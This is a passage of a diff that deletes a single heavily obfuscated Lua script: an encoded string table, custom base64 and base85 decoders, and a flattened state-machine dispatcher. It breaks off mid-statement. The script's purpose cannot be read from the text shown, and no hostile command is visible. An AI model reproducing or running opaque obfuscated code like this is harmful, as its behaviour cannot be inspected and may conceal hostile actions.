@@ -1,1 +1,554 @@
-return(function(...)local m={"=Bi(0M]+)bEm)XTT2cC_\\hE.$=#_Pf<<=)dO4gCt2mr/g%I7j--:t8%:IlEk(<=)WY","JXUxZn10KT7==","JDqT=","=5Q2@_Bge-IkonFGq;k";"J0bO+mlr6ThWCR1xh";"=hnDO<#fpd23)PqU7W;o?tX";"=M[Qj-qOJ]U7WC/","Jwbr6TdTVTBAYT84LmDWqHUwYHUlVSM0La50K","Jr5p6mU0K";"J0U0omOW+n5X=","=hnDO<#fphGB*6g_hnP43";"Jm5Ocm1X=","=M0Yg\\7Y,h\'Z-EYQFsu]@","Jr5YYSUAz","=u_UK7!q:+R7A";"=#l=+m7t","=h=-u-kFOJ(B/","J0UYqSUX=","=hnafdJs86ikZ6+";"Jk1NzmUOFabX=","=h`s22M+rM-Zt";"=hnDO<#fpt^JW*_@#HP";"=3k?m:","=\"s+ZP)ZQRE3)P]:#7L4";"J0DWYThYFTg0qXb0Km5YGr/==";"JkYW2Ih0Fabphr/==","JnQ==";"=q;Hs*Z#i.","JIbNGr/==","=5`+iX5`+ji#kbH%J8$","JAU0zabpFRU0GR1A6","J0XY3SBwFrDH=","Jk1uZrb0ya1wYSQ==","JS5OLr/==";"J/qOkXh0g/XNlIKoFjV==","JmUYLrDWqa1u7","JXBAKSbLY","=MCLG`","=hnDO<#fgYF4!^#*\"@@i3Z&,A+#>^3$]L?!iq67mQ";"=M0qojZp09j]^Pd";"=_6","=0(o1\\q6`j:kFX^&q67,TkQ?";"JXUOKr1Nq";"JHgrYnV==","=u_U;.!q9gpkV]7uBR6355`+i-JKQHW%$l(M3\'tiR","=Em";"=ko24.B/";"=u_Uo?!k%X@k,*)pHjOr,","J0gmYr1NIrDwbR1WY";"=t\\&3%","JmUpFm1udrDH=";"JRgAqTOpKrDOurDWq";"J/bpLTUxYmU0h","=!_Yop3.3n-";"=VJJUV4r","=VJJUV";"J/BwYaDAY";"=h=a&%#E,[)kQ]OskZf4T","=hnDO<#f@aK0L#-6J8m","Jrb0qrb0FmV==";"=J\"VKj#$l3F7Yr";"=F\"1+g","Jm1N7a1WJ","=0\"\'l&0D[";"JAU0bkU0FrU0Kk1NqT5v=";"JvwEYZKQ=","=0L#-6J8m","JXbWZSUX=","=qarNE#7eAI";"=V!%Zo";"JvwEId84XSBAZS84kr1m+TBAKa1A6","=_0";"JkgAqTlmYmQ==";"JRgAqTgyPjKphRDWGSBwhj5W6SkpZTUh6mb0dRUp6RBy6yIXbWzlB9IybWIQbW3h7W3TBWKpXWbqokIyukI0AWgrX0UWURUuYnOmbkOyqmgO4n00cmYY41hYoRDwXX3axAUwtnkuXSlO3azYr9Xp6I5x1XXrNXXmRA7==","=hnafU7Wb2PkoQ","JI5OLr/==";"J/bpcSBH=";"=V27HLMCQ";"JvwE9JK4XSBQVyK4fSbm6TK4Wa1YzHl0or1WumUOhSBy=","JT5womUZuS1HPjKpqnD4Y2XOzTb0qw5Yh2IlKWIhb93XuyGhxyzhu9krB2Iluy8rC2IluyQ==";"Jwbr6TdTVR1N+mUYZS84ba1xurk4LmDWqHUwYHUlVSM0La50K","=3CBo<U2ghl7@jB,qXJQ";"=hA5N`5,S>";"=ko2hakVZ","=BRb$!3.J","JI1puTb08mDAqSbox/bx+abc=","JAU0bkg0dAU0bR1WYI1phr/==","=3]T7?q[*\\jq2";"J/bpKS50KX5OhRD0z";"=q[^jWq0T","=u_+cJuEuBEhAhs)#KHrr7WCLd";"=u_+Ue","=h?aJG","J/bpuSM/=","JT50xm10zmQ==";"=7Y,H","=VJa*NkZ--";"JXbYPr/==","JAUOqr0A+S1X=";"J0U0omlwumgA6SV==","JTBAKR1NM","JRgAqTgyPjKpKaDTFrbYqRg0dmDWYT5W6SMAYSM/FabpLjqAYmhZYS5AYTdphrDrCm1H6S1O+SdplrDrHm1HFSg0Z";"=5Q2@kq67,TkQ?";"JvwE2Zd4XSBQVyK4fSbmZrUpKrDyVXD0YHluZRDyVADZYaB0qa1q=";"JAq0X";"=!0","=!_&","Jk1mFSBwYAB0+k1NzrD/=";"Jk1o=";"=F8l8h7t";"=7TT=";"=5Z@hR";"=V2Zj","=Tb","J0Upqa17=","JDupcr1o=","=0^qBG7pr";"=#l+lk","=V*=tD7i)c%q2","=hnD#dBgheZ7Yr","=!B8_]q6&","=]<e\\s";"=7t","JRgAqTgyPjKphRDWGSBwhj5W6SkpZTUh6mb0dRUp6RBy6yIXbWIQxW3X7WzQ7yzQby3yoWkp+90Wdrz08/umoWY0FWUmXX5NInO0x0I07A3r0Wb+ljDZw9UWJIBCbSg41S3XNIq+KXY+C004JaGwWIM09khrdru0qaV==";"=5FJ5O7YlkOBRSir]Lk^","JAU0bkg0dDuwYTUpKmlAZmUlFmgZq","=V!%Zo0O`JqJd","=]+[tM";"JjMAomQ==","J2UHE2Ur6SM/VabpcSBHpHMwMadVKWIXcyGXuj3HuWkhd2hAYmG76r5pFm3ovr5pFm84GSbx6TGqdT5mdf3luy87uy87KWIX+HGNHm1HVmGHFWI76r5pFm3ovjbHE";"=5/>a[q2","JR1NcR1NY","J0UZ+abLFrDWz";"=Z-Ec)7s<ga]K","=5Q2@_Bge;TBggC;]OU@^qCuHC]e`:;","=B!VVjJd","=5FJ5O7Ylj\"2cTE","=7SN^";"=u_UL%!qgLH#Jq@\'Bgc<","=hcD437W6B\'";"J/B0KT50FmlWZS10Ka/==","=hAh(iq[96qV:K#;";"J/5OGRbmKSB0FrlW6SUpKy7==";"=hnDO<#f@@iqCpl3#KlF","JRDW5R1xY","=Zp1\"Aq[n\')]K","JXUxZn10KAB0+";"JAU0bkg0dXM0FS50KXBAZTMAYrQ==";"J0XYImgw6RbX=","=h?aj6q6JfK2_d;p3)PG";"JXD0ZrQ==";"JvwEkFK4OTBAZmy9LTBA+abOzHUAYHO4caDAZr5pKS1l=";"=hAh@AB)@";"=#BQ8F";"JabxZSDQ=","JAU0zmgw6n/==";"=V*97R#l=+Tq[9\'1";"J/bpFr5YKSXwqSV==";"=";"JIUOdr17=","JH8ZQ";"=q;l%5#KC";"=0<K]\\7@@A,5ZgOJJ85*";"=u_+U<","=5/mb@";"JI1pdR1xY/MAF";"JS1OqRQ==";"Jwbr6TdTVSUYLRD/VSD0zm84drk4ZHUNuS1wYTV==";"=5QE53Bo";"J050GmUpKyV==";"JXlpI0Q==";"JX5YGROAYng/=";"=hAh(GqCWW","=0s`>";"JHU0or1Wu7Pi3L10z","JXly=";"JI1phrDy=";"JvwEYd/==";"=F\"1+gq6JP&q5d0","=]<Abo3)P]:#7LIZkZ6+";"JTUO+TMy=","=F\"1+>qUE7","=#7Le]BR6BP","=h`sB+VBl5UFYQ";"=t\\&>Rq5d9";"J0UpuabZOS5OdSU0h";"J0U0omlW6SUpKy7==";"=0+!BDJW\'Q`2\'7N";"=_l/!a#l=Unq2","JX50zrDA2SYW7aDmF";"=]^4@j#7et<q%.go#KHU]","=#Jq/aq2","JvwEUY840Tb0KkX/=","=7&u\'";"=h_#q?]h.ae7&gfpkZfT$kV*a,k,Y","=M5g<tq678","JXUpzRDA+Sbo=";"=hcD437W[Aj]LM\'";"J/M0qmUpF";"JR1NzrDwq","=#$`\\";"JT50ZrUr+SUX=";"Jyk4YnU0GmT9M7PW6","=hE50WhtC]L7WTa)J\"__","=ZbtZW#M","=]+[tM#c^,:qM:$a7W6qkko2mZkZ;ah3kRe,7W0B<bSe_]IH@hOIlkb>mqKAXI7&$>bh6dXBqDEf4SZ`lhQH$:M[IT!mq?=>Jp.\"<]8lom_KtZ/B2(bVh?SgrJ89%5Il;HdbXNNR55s\"8V2`n2VRgIc79","JmUYqSUX=";"JAbpqRUOL/5pcrQ==","JAU0bkg0dHgaKjGXVoC8dHlx6rbmYTV==";"=MLY>)hn-^2q5=";"=FXfi","=V:>uR7#uH\\7A","JaD47SUYGaDA+Sbo6RMW6SV==";"=hnDO<#f@@iqCW^lq+VRp";"J0bO+mQ==","J05YYmB46TMAIRD+Y";"=M[Qj-q2","JvwERV849SBr6HlOGrDWzSK4ZSK4lrDrHm1HZ";"=#J]h!";"Jrb0qRg0+";"=u_U\"_!q:+RkF\\F,","=*h";"JmU0omQ=="}for p,C in ipairs({{1;223},{1;24};{25,223}})do while C[1]<C[2]do m[C[1]],m[C[2]],C[1],C[2]=m[C[2]],m[C[1]],C[1]+1,C[2]-1 end end local function p(p)return m[p+18068]end do local p=table.insert local C=string.char local Z=string.len local u=type local x=m local h=table.concat local G={["1"]=6,["7"]=35,["/"]=54,K=63;C=49,["2"]=39,["&"]=40,L=75,["^"]=74;p=68,["9"]=84,A=57;k=31;["*"]=11,f=61;t=30,["<"]=19,H=62;X=45,_=28;b=15;["`"]=53,J=34;["$"]=9,W=69,m=18,["4"]=16,["3"]=38,B=36,Z=26,Q=80;P=7;[","]=82,["%"]=52,d=60;V=27;["="]=56,e=20;c=2;[":"]=12,["["]=50;[";"]=78,n=83,O=46;E=3;["6"]=51;o=81,s=70;["0"]=24,l=8,h=21;I=17,R=65;["?"]=29,D=43,["+"]=48,[")"]=59;["-"]=42,G=58,a=79;j=76,M=23;["@"]=67;["("]=73;["5"]=22,Y=41,U=47,["."]=4,N=0;["]"]=33,r=5,S=14;["#"]=37,i=64,["\'"]=1,["\""]=72;g=66,["!"]=10;["\\"]=55;T=13;q=32,["8"]=71;[">"]=44;u=77;F=25}local a=string.sub local H={d=34,["5"]=38;H=8;M=39;k=18;u=53;["/"]=16,J=43;U=6,L=45;X=20,R=26;I=19,s=59,e=63,j=11,N=57;h=36;["6"]=47,Z=33,["0"]=21,b=54,K=50;n=30;x=49,q=52,["8"]=2;g=7;c=44,S=27;y=12;t=42,G=35,O=5;r=25;["9"]=14,v=60,A=17;o=56,["1"]=22;Y=37;F=46,["3"]=3,V=32;C=40;i=31;["7"]=48;B=55;["+"]=41;W=13,P=58;l=4;Q=0;w=9,E=62;p=61;a=24;f=10;z=51;T=28;m=29,["2"]=15,D=23,["4"]=1}local j=math.floor for m=1,#x,1 do local X=x[m]if u(X)=="string"then local u=a(X,1,1)if u=="J"then X=a(X,2)local u=Z(X)local G={}local P=1 local q=0 local T=0 while P<=u do local m=a(X,P,P)local Z=H[m]if Z then q=q+Z*(64^((3-T)))T=T+1 if T==4 then T=0 local m=j(q/65536)local Z=j((q%65536)/256)local u=q%256 p(G,C(m,Z,u))q=0 end elseif m=="="then p(G,C(j(q/65536)))if P>=u or a(X,P+1,P+1)~="="then p(G,C(j((q%65536)/256)))end break end P=P+1 end x[m]=h(G)elseif u=="="then X=a(X,2)local u=Z(X)local H={}local P=1 while P<=u do local m=(u-P)+1 local Z=m>=5 and 5 or m local x=0 local h=Z>1 for m=0,4,1 do local p if m<Z then local C=a(X,P+m,P+m)p=G[C]if not p then h=false break end else p=84 end x=x*85+p end if h then local m=j(x/16777216)%256 local u=j(x/65536)%256 local h=j(x/256)%256 local G=x%256 if Z==5 then p(H,C(m,u,h,G))elseif Z==4 then p(H,C(m,u,h))elseif Z==3 then p(H,C(m,u))elseif Z==2 then p(H,C(m))end end P=P+Z end x[m]=h(H)end end end end local C={p(-18006);p(-17958),p(-18045),p(-17899),p(-18062),p(-17848),p(-17963),p(-17871);p(-17867);p(-17902);p(-17906),p(-17891);p(-17931),p(-17949),p(-17927),p(-18030);p(-17930);p(-18060),p(-17913);p(-17912),p(-17960),p(-17863);p(-17916),p(-18008),p(-17874),p(-17968);p(-17845),p(-18032),p(-17966),p(-17894);p(-17873),p(-17954),p(-17901);p(-17926),p(-18048),p(-17882);p(-17884);p(-18001);p(-17890);p(-18066);p(-17881);p(-17847),p(-18044),p(-18051),p(-18055),p(-18053);p(-18022),p(-18065);p(-17888);p(-17857);p(-17988);p(-18027),p(-17951),p(-17876),p(-17950),p(-17911);p(-17879);p(-17904);p(-17948),p(-17868);p(-17921),p(-17989),p(-17919);p(-17846),p(-17998);p(-17994),p(-17903),p(-17956),p(-17967),p(-17895);p(-17922),p(-17928);p(-17937);p(-17859);p(-17943);p(-17849),p(-17978),p(-18036);p(-17877),p(-17850);p(-17992);p(-17917),p(-18035),p(-17976),p(-18033),p(-18056);p(-18007);p(-17972);p(-18034),p(-18054);p(-17984),p(-17861);p(-17997),p(-17925),p(-17929);p(-17908);p(-17987),p(-17900),p(-17941),p(-18037),p(-17907),p(-18067),p(-17955),p(-18014);p(-17858),p(-17977);p(-18018),p(-18000),p(-17993);p(-17852),p(-17938),p(-18059),p(-17946),p(-18042),p(-18047);p(-17945),p(-18031);p(-18041),p(-17932);p(-18024),p(-17923),p(-18012),p(-18063),p(-18016),p(-17896);p(-18028),p(-18003);p(-17875);p(-17975),p(-17944);p(-17982),p(-18010),p(-17974)}return(function(m,Z,u,x,h,G,a,H,j,X,P,q,T,A,o,y,B,g,S,d,R,l,Y,b,Q,r,s,O,L)s,g,b,T,S,L,Y,o,O,d,B,Q,r,R,q,y,A,l=function(p)for m=1,#p,1 do R[p[m]]=1+R[p[m]]end if m then local Z=m(true)local u=H(Z)u[C[74]],u[C[66]],u[C[72]]=p,A,function()return-2371713 end return Z else return P({},{[C[66]]=A,[C[74]]=p,[C[72]]=function()return-2371713 end})end end,0,function(m)return h(m,1,m[C[61]])end,function(m,p,C)local Z=s(p)local u=function(...)return l(m,S(...),p,Z,x and x(1)or C)end if X then X(u,C)end return u end,function(...)return{[C[61]]=Z(C[3],...),...}end,function(m,p,Z)local u=s(p)local h=function(h,G,a,H)return l(m,{h;G,a;H;[C[61]]=4},p,u,x and x(1)or Z)end if X then X(h,Z)end return h end,{},function(m,p,...)if x and m==x then local m=...if m==nil or m==1 then return p end end return m(...)end,function(m)R[m]=R[m]-1 if R[m]==0 then R[m],Y[m]=nil,nil end end,function(m,p,Z)local u=s(p)local h=function(h,G,a)return l(m,{h;G,a,[C[61]]=3},p,u,x and x(1)or Z)end if X then X(h,Z)end return h end,function(m,p,Z)local u=s(p)local h=function(h)return l(m,{h,[C[61]]=1},p,u,x and x(1)or Z)end if X then X(h,Z)end return h end,function(m,p,Z)local u=s(p)local h=function(h,G,a,H,j)return l(m,{h;G,a;H,j;[C[61]]=5},p,u,x and x(1)or Z)end if X then X(h,Z)end return h end,function(m,p,Z)local u=s(p)local h=function(h,G,a,H,j,X)return l(m,{h;G;a;H;j,X;[C[61]]=6},p,u,x and x(1)or Z)end if X then X(h,Z)end return h end,{},function()g=g+1 R[g]=1 return g end,function(m,p,Z)local u=s(p)local h=function(h,G)return l(m,{h,G;[C[61]]=2},p,u,x and x(1)or Z)end if X then X(h,Z)end return h end,function(m)local p,C=1,m[1]while C do R[C],p=R[C]-1,1+p if 0==R[C]then R[C],Y[C]=nil,nil end C=m[p]end end,function(m,Z,x,h,G)local a,H,X,P,T,A,g,R,l,s,f,I,W,K,V,M,w,F,t,J,E,v,e,k,D,n,z,U,N,i,c,ms,ps,Cs,Zs,us,xs,hs,Gs,as,Hs,js,Xs,Ps,qs,Ts,As,os,ys,Bs,gs,Ss,ds,Rs,ls,Ys,bs while m do if m>8749315.5 then if 12806179>m then if m<10507691.5 then if m>9466217.5 then if m<9954649.5 then if m<9650656.5 then if 9548199>m then if 9483780>m then As=C[12]I=G[As]As=nil As=C[124]ds=I[As]I,As=nil,nil As,U,V=180,255,80 I=o(ds,G,As,V,U)ds,As,V,U=nil,nil,nil,nil M=I I=nil m=7651640 elseif m<9507647 then m=i i=nil v=Xs Xs=nil m=14333101 else V=C[12]As=G[V]V=nil V=C[124]I=As[V]As,V=nil,nil U,V,W=255,255,255 As=o(I,G,V,U,W)I,V,U,W=nil,nil,nil,nil Ys=As As=nil m=8728250 end else if m<9583940.5 then I,qs,P,Ys,U,M,As,W,ds={},0,C[106],{},C[60],C[128],C[9],0,C[114]V={[U]=W;[P]=qs}W,U,qs,P=nil,nil,nil,nil U,W=C[95],0 hs={[M]=Ys;[ds]=I;[As]=V;[U]=W}Ys,M,I,ds,V,As,W,U=nil,nil,nil,nil,nil,nil,nil,nil Xs=hs hs=nil m=8134838 else hs=nil hs=nil Xs=O(Xs)Xs=nil m=2794497 end end else if 9751797.5>m then gs=C[4]js=G[gs]gs=nil Hs=Y[x[1]]gs=o(js,G,Hs)js,Hs=nil,nil m=gs and 14007516 or 2601903 gs=nil elseif 9840982.5>m then ms=C[38]Ss=gs[ms]ms=nil Hs=Ss Ss=nil m=10514316 elseif 9917713>m then Ss,Hs,ms=C[58],gs,2575399>=11911007 Hs[Ss]=ms Hs,Ss,ms=nil,nil,nil m=10972152 else U,Rs,qs,P=nil,nil,nil,nil W,E=m,0 A=#V Rs=A>E qs=m E,A=nil,nil P,m=Rs,Rs and 108459 or 16693781 Rs=nil end end else if m>10327656.5 then if m<10367256.5 then v=1 bs=Y[gs]Ss=bs+v v,bs=nil,nil Y[gs]=Ss Ss=nil bs=C[96]Ss=G[bs]bs=nil v=B(10761727,{Hs,gs},G)bs=o(Ss,G,v)Ss,bs,v=nil,nil,nil ms=nil ms=nil ys=nil ys=nil m=14869488 elseif m<10386651 then m=M M=nil i={[f]=hs}hs,f=nil,nil n=C[97]n=v[n]n=o(n,G,v,c,Xs,i)v,c,Xs,i=nil,nil,nil,nil v=C[131]v=n[v]v=o(v,G,n)v,n=nil,nil gs=nil gs=nil ys=nil ys=nil bs=nil bs=nil m=8160717 elseif 10447966.5>m then m=js and 341622 or 3072598 js=nil else gs=4215284~=13953459 Hs=gs gs=nil v=C[53]gs=bs[v]v=nil Ss=gs gs=nil m=6852831 end else if 10025121.5>m then bs,c=p(-18013),C[39]n=G[c]c=nil c=o(n,G,ys)n=nil n=C[129]v=c==n n,c=nil,nil m=v and 10603883 or 713498 v=nil elseif m<10153358.5 then ys=C[127]ms=gs[ys]ys=nil ys=0 Ss=ms<=ys ys,ms=nil,nil Hs=Ss Ss=nil m=15821477 elseif 10255844.5>m then n=C[39]v=G[n]n=nil Xs=C[68]c=G[Xs]Xs=nil n=o(v,G,c)v,c=nil,nil v=C[129]bs=n==v v,n=nil,nil ms=bs bs=nil m=1349362 else c,ys=C[10],C[15]js=Y[x[1]]v,ms,bs,Xs,Ss=C[6],p(-18061),C[31],C[90],C[13]n={[c]=Xs}Xs,c=nil,nil Xs=Y[x[2]]c=C[53]Hs={[Ss]=ms;[ys]=bs;[v]=n;[c]=Xs}ms,Ss,bs,ys,n,v,Xs,c=nil,nil,nil,nil,nil,nil,nil,nil gs=o(js,G,Hs)js,gs,Hs=nil,nil,nil m=nil T=S()end end end else if m>9176936 then if m<9374735.5 then if m>9342661 then if 9354012>m then M=C[36]hs=G[M]M=nil M=C[14]f=hs[M]hs,M=nil,nil Xs=f f=nil m=16051850 else ys,c=m,C[23]n=G[c]v=m c=nil m,bs=n and 13350818 or 4312225,n n=nil end else if 9206023>m then gs=Y[x[1]]m,js=gs and 10394866 or 7732865,gs gs=nil elseif m<9277340 then js=Y[x[1]]gs=o(js,G)js,gs=nil,nil gs=C[49]js=Y[x[2]]gs=js[gs]gs=o(gs,G,js)gs,js=nil,nil js=Y[x[3]]Hs=Y[x[4]]gs=o(js,G,Hs)js,gs,Hs=nil,nil,nil T=S()m=nil else gs=C[115]js=G[gs]gs=nil m=js and 12413405 or 1794990 js=nil end end else if 9386028.5>m then M=C[53]hs=bs[M]M=nil f=#hs hs=nil hs=0 i=f>hs hs,f=nil,nil c=i i=nil m=11713152 elseif m<9386325 then As,E,t=V,m,C[55]P=Ys[As]Rs=m as=P[t]t=nil t=1 H=as==t t,as=nil,nil as=C[108]A=H and as E,H,as=nil,nil,nil E=C[121]qs=A or E Rs,A,E=nil,nil,nil E=C[110]A=G[E]E=nil E=C[102]Rs=A[E]A,E=nil,nil t,l=C[111],C[26]H=M[As]a=P[l]l=nil Ps,s=C[73],C[92]k=G[s]s=nil w=C[55]os=P[w]w=nil s=o(k,G,os)k,os=nil,nil os=C[17]k=qs..os os=nil g=s..k k,s=nil,nil l=Ps..g g,Ps=nil,nil Cs=a..l l,a=nil,nil as=t..Cs Cs,t=nil,nil E=H..as as,H=nil,nil A=o(Rs,G,ds,E)Rs,A,E=nil,nil,nil As=nil As=nil P=nil P=nil qs=nil qs=nil m=12755799 elseif 9420321>m then g=Y[l]s=C[106]k=o(g,G,s)g,k,s=nil,nil,nil m=420063 else js=Y[x[1]]gs=p(-17969)gs=js[gs]gs=o(gs,G,js)gs,js=nil,nil js=nil Y[x[1]]=js js=nil m=440968 end end else if m>9085078 then if m<9131475 then V=C[12]As=G[V]V=nil V=C[124]I=As[V]As,V=nil,nil W,U,V=255,255,255 As=o(I,G,V,U,W)I,V,U,W=nil,nil,nil,nil Ys=As As=nil m=10642923 elseif 9150523.5>m then m=gs and 10501067 or 6852831 gs=nil elseif 9153128>m then R=C[118]D=G[R]R=nil K=D D=nil m=13798651 else Hs=C[110]gs=G[Hs]Hs=nil Hs=p(-17959)js=gs[Hs]gs,Hs=nil,nil ms=C[47]Ss=Y[x[1]]Hs=Ss[ms]Ss,ms=nil,nil Ss=1 gs=o(js,G,Hs,Ss)js,Hs,Ss=nil,nil,nil js=q()Y[js]=gs gs=nil Hs=C[96]gs=G[Hs]Hs=nil ms=L(14873063,{js},G)ys={o(gs,G,ms)}Hs,Ss=ys[1],ys[2]ys,gs,ms=nil,nil,nil ms,m=Hs,Hs and 1115093 or 8293684 end else if m<8914334.5 then if 8832038>m then M=C[91]hs=G[M]M=nil M=o(hs,G)hs=nil i=M M=nil m=13198713 elseif m<8894961.5 then W,P,qs,Rs=C[60],0,C[106],0 U={[W]=P,[qs]=Rs}P,W,Rs,qs=nil,nil,nil,nil As=U U=nil m=4544601 else T=S(Hs)m=nil end else if m<8995074.5 then R=C[46]e=y(16090155,{D},G)K=Y[D]K[R]=e K,R,e=nil,nil,nil K=q()R=Q(15359580,{D},G)Y[K]=R R=nil us=C[2]e=Y[t]R=e[us]e,us=nil,nil us=d(9198161,{as;H;t;Ss,os,n;bs;gs,V,As;s;I;K,f},G)e=C[8]e=R[e]e=o(e,G,R,us)e,R,us=nil,nil,nil Hs=nil Hs=nil gs=O(gs)gs=nil Ss=O(Ss)Ss=nil ms=O(ms)ms=nil ys=O(ys)ys=nil bs=O(bs)bs=nil n=O(n)n=nil v=nil v=nil c=nil c=nil Xs=nil Xs=nil f=O(f)f=nil i=nil i=nil M=O(M)M=nil Ys=O(Ys)Ys=nil ds=O(ds)ds=nil hs=O(hs)hs=nil I=O(I)I=nil As=O(As)As=nil V=O(V)V=nil U=O(U)U=nil P=O(P)P=nil qs=nil qs=nil Rs=nil Rs=nil A=nil A=nil E=O(E)E=nil H=O(H)H=nil as=O(as)as=nil W=nil W=nil t=O(t)t=nil a=nil a=nil Cs=O(Cs)Cs=nil l=O(l)l=nil Ps=nil Ps=nil k=O(k)k=nil g=nil g=nil s=O(s)s=nil w=nil w=nil os=O(os)os=nil D=O(D)D=nil K=O(K)K=nil m=nil T=S()else Hs=C[71]gs=G[Hs]js=Z Hs=nil Hs,Ss=C[99],C[114]Hs=gs[Hs]Hs=o(Hs,G,gs,Ss)gs,Ss=nil,nil Ss=C[71]gs=G[Ss]Ss=nil ms,Ss=p(-17995),C[99]Ss=gs[Ss]Ss=o(Ss,G,gs,ms)gs,ms=nil,nil gs=q()Y[gs]=Ss Ss=nil ms=C[71]Ss=G[ms]ms=nil ms=C[99]ms=Ss[ms]ys=p(-18019)ms=o(ms,G,Ss,ys)Ss,ys=nil,nil Ss=q()Y[Ss]=ms ms=nil ys=C[71]ms=G[ys]ys=nil ys,bs=C[99],p(-17855)ys=ms[ys]ys=o(ys,G,ms,bs)ms,bs=nil,nil ms=q()Y[ms]=ys ys=nil bs=C[71]ys=G[bs]bs=nil bs=C[99]bs=ys[bs]v=p(-17961)bs=o(bs,G,ys,v)ys,v=nil,nil ys=q()Y[ys]=bs bs=nil v=C[71]bs=G[v]v=nil v=C[99]v=bs[v]n=p(-18004)v=o(v,G,bs,n)bs,n=nil,nil bs=q()Y[bs]=v v=nil c=p(-17856)n=Hs[c]c=nil v,m=n,n and 7813869 or 13940559 n=nil end end end end end else if m>11683205.5 then if m>12118865 then if m>12539792 then if 12607913>m then js=nil js=nil m=nil T=S()elseif 12708825>m then m=ys ys=nil gs=ms ms=nil m=13578780 elseif m<12780616.5 then P,V=not W,V+U As=V<=I As=P and As P=V>=I P=W and P As=P or As P=nil P=9386083 m=As and P P,As=nil,nil As=3316603 m=m or As As=nil else v=C[71]bs=G[v]v=nil v=C[26]ys=bs[v]bs,v=nil,nil Hs=ys ys=nil m=1047353 end else if m<12240277 then m=hs hs=nil m=Xs and 7367258 or 2794497 Xs=nil elseif 12354353.5>m then P,qs=U(W,P)m=P and 13688192 or 7847999 elseif 12469507>m then gs=C[115]js=G[gs]gs=nil gs=S(o(js,G))js=nil T=S(b(gs))gs=nil m=nil else Ss=Y[x[1]]ms=C[47]Hs=Ss[ms]Ss,ms=nil,nil gs=#Hs Hs=nil Hs=0 js=gs>Hs Hs,gs=nil,nil m=js and 9155711 or 5898490 js=nil end end else if m>11846489.5 then if 11888207.5>m then m=bs bs=nil ms=ys ys=nil m=8293684 elseif 11950025.5>m then qs,ds=C[110],V P=G[qs]qs=nil qs=C[102]W=P[qs]P,qs=nil,nil Rs,A=C[26],C[55]qs={[Rs]=ds;[A]=U}Rs,A=nil,nil P=o(W,G,Ys,qs)W,P,qs=nil,nil,nil ds=nil ds=nil U=nil U=nil m=7943604 elseif 12026467>m then Hs=C[52]gs=Y[x[1]]js=gs[Hs]gs,Hs=nil,nil m=js and 8217526 or 12553975 else Hs=C[71]js=G[Hs]Hs=nil Ss,Hs=p(-18002),C[99]Hs=js[Hs]Hs=o(Hs,G,js,Ss)js,Ss=nil,nil js=q()Y[js]=Hs Hs=nil Ss=C[96]Hs=G[Ss]Ss=nil ys=y(16584623,{js},G)bs={o(Hs,G,ys)}ms,Ss=bs[2],bs[1]bs,Hs,ys=nil,nil,nil bs,ys=m,Ss m=Ss and 5670127 or 2880004 end else if m>11738674.5 then if 11783489>m then m,js=7653592,Hs else A=C[92]Rs=G[A]A=nil H=Y[f]as=C[95]E=H[as]H,as=nil,nil A=o(Rs,G,E)Rs,E=nil,nil Rs=p(-17869)qs=A..Rs Rs,A=nil,nil W=qs qs=nil m=8262749 end else if 11719548>m then m=Xs Xs=nil v=c c=nil m=10651654 elseif 11726237>m then K[R]=e K,R,e=nil,nil,nil e=Y[D]us=C[125]R=e[us]e,us=nil,nil K=not R R=nil m=K and 6950863 or 8932441 K=nil else Hs=1 T=S(Hs)Hs=nil m=nil end end end end else if m>10986540.5 then if m<11343673.5 then if 11007440>m then m=n n=nil ys=v v=nil m=2880004 elseif 11076321>m then qs=Y[ms]Rs=C[67]W=qs[Rs]qs,Rs=nil,nil qs=p(-17909)qs=W[qs]Rs=C[44]qs=o(qs,G,W,Rs)W,Rs=nil,nil Rs=B(881789,{U;hs},G)W=C[8]W=qs[W]W=o(W,G,qs,Rs)qs,Rs=nil,nil Y[P]=W W=nil m=16596167 elseif 11230249>m then qs=C[114]P=ds[qs]qs=nil U=P P=nil m=7493062 else i,M=m,C[39]hs=G[M]M=nil M=o(hs,G,c)hs=nil hs=C[75]f=M==hs hs,M=nil,nil m,Xs=f and 957448 or 9489200,f f=nil end else if 11383829.5>m then T=S()m=nil elseif 11434112.5>m then As=C[12]I=G[As]As=nil As=C[124]ds=I[As]I,As=nil,nil As,V,U=45,20,75 I=o(ds,G,As,V,U)ds,As,V,U=nil,nil,nil,nil M=I I=nil m=4385793 elseif 11559682.5>m then U=C[39]V=G[U]U=nil U=o(V,G,ds)V=nil V=C[110]As=U==V V,U=nil,nil M=As As=nil m=5973031 else Ss=#js ms=0 Hs=Ss>ms ms,Ss=nil,nil gs=Hs Hs=nil m=6243357 end end else if 10712703>m then if m>10647288.5 then if 10657666.5>m then m=n n=nil gs=v v=nil m=9150502 else m=M M=nil i={[f]=hs}hs,f=nil,nil n=C[97]n=v[n]n=o(n,G,v,c,Xs,i)v,c,Xs,i=nil,nil,nil,nil v=C[131]v=n[v]v=o(v,G,n)v,n=nil,nil v=Y[x[3]]Xs=C[37]c=ys[Xs]Xs=nil Ys=bs Xs=Y[x[4]]f,ds,M=C[50],m,m m=bs and 9112448 or 10642923 end else if m<10559099.5 then m=Hs and 9882106 or 10972152 Hs=nil elseif 10623403>m then n=C[96]v=G[n]n=nil Xs={o(v,G,ys)}c,n=Xs[2],Xs[1]Xs,v=nil,nil m,v=n and 11321807 or 14333101,n else m=ds ds=nil m,hs=Ys and 10378436 or 6037999,Ys Ys=nil end end else if 10820189>m then gs=C[68]js=G[gs]gs=nil ms=C[92]Hs=Y[x[1]]Ss=G[ms]ms=nil ys=Y[x[2]]ms=S(o(Ss,G,ys))Ss,ys=nil,nil gs=o(js,G,Hs,b(ms))js,gs,Hs,ms=nil,nil,nil,nil T=S()m=nil elseif m<10908768.5 then ds=C[12]Ys=G[ds]ds=nil ds=C[124]M=Ys[ds]Ys,ds=nil,nil As,I,ds=35,10,20 Ys=o(M,G,ds,I,As)M,ds,I,As=nil,nil,nil,nil hs=Ys Ys=nil m=1008934 elseif m<10955519 then gs=Y[x[1]]js=gs gs=nil m=3412726 else js=nil js=nil gs=nil gs=nil T=S()m=nil end end end end end else if m<14811323 then if 13707072>m then if m<13305320 then if 13217425.5>m then if m>13071838.5 then if m<13173760 then m=Hs Hs=nil js=gs gs=nil m=16058398 else m=f f=nil c,m=i,i and 14833437 or 6397382 i=nil end else if 12810372>m then m,gs=Hs and 16088250 or 13578780,Hs elseif 12904345>m then Ss=C[38]Hs=Y[x[1]]gs=Hs[Ss]Hs,Ss=nil,nil js=gs gs=nil m=3132962 else 